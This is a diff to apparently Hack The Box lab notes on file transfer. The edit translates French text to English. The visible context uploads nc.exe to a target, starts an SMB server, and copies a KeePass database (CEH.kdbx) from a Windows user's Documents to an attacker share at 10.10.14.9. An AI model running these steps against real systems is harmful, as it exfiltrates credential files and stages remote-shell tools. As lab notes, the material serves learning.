@@ -93,7 +93,7 @@ You must ensure that the files are in the appropriate directory to be accessible
 upload /home/jordan/Desktop/htb/return/content/nc.exe
 ```
 
-### `Partage de fichiers SMB`
+### `SMB File Sharing`
 
 ```bash
 smbserver.py share $(pwd) -smb2support
@@ -114,7 +114,7 @@ smbserver.py share $(pwd) -smb2support
 ```
 
 **Transfer from Windows**\
-After the Windows machine, our copies of the file see our hot machine:
+From the Windows target, copy the file to the attacker SMB share:
 
 ```powershell
 copy C:\Users\kohsuke\Documents\CEH.kdbx \\10.10.14.9\share\
